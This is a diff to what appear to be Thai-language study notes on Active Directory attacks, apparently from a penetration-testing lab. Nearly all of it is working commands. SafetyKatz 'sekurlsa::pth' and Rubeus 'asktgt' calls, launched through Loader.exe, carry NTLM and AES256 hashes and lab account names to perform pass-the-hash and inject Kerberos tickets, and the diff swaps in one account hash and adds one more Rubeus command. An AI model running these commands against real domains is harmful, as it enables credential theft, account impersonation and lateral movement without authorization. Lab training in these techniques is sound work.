@@ -31,7 +31,7 @@ SafetyKatz.exe "sekurlsa::pth /user:administrator /domain:dollarcorp.moneycorp.l
 
 ```powershell
 # แบบที่ 1 — ใช้ NTLM Hash (ไม่ต้องการสิทธิ์ Admin)
-.\Loader.exe -path .\Rubeus.exe -args asktgt /user:techadmin /rc4:89b328bd1f40c088e1ba7646013a867a /domain:tech.corp /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
+.\Loader.exe -path .\Rubeus.exe -args asktgt /user:techservice /rc4:c1c22b74ac5f2254b877937fe735fba1 /domain:tech.corp /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
 
 # แบบที่ 2 — ใช้ AES256 (เงียบกว่า แต่ต้องการสิทธิ์ Admin)
 Rubeus.exe asktgt /user:administrator /aes256:abc123... /opsec /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
@@ -49,6 +49,10 @@ SafetyKatz.exe "sekurlsa::pth /user:administrator /domain:dollarcorp.moneycorp.l
 
 ```powershell
 C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "sekurlsa::pth /user:svcadmin /domain:dollarcorp.moneycorp.local /aes256:6366243a657a4ea04e406f1abc27f1ada358ccd0138ec5ca2835067719dc7011 /run:cmd.exe" "exit"
+```
+
+```powershell
+.\Loader.exe -path .\Rubeus.exe -args asktgt /user:techservice /rc4:c1c22b74ac5f2254b877937fe735fba1 /domain:tech.corp /dc:tech-dc.tech.corp /ptt
 ```
 
 ---
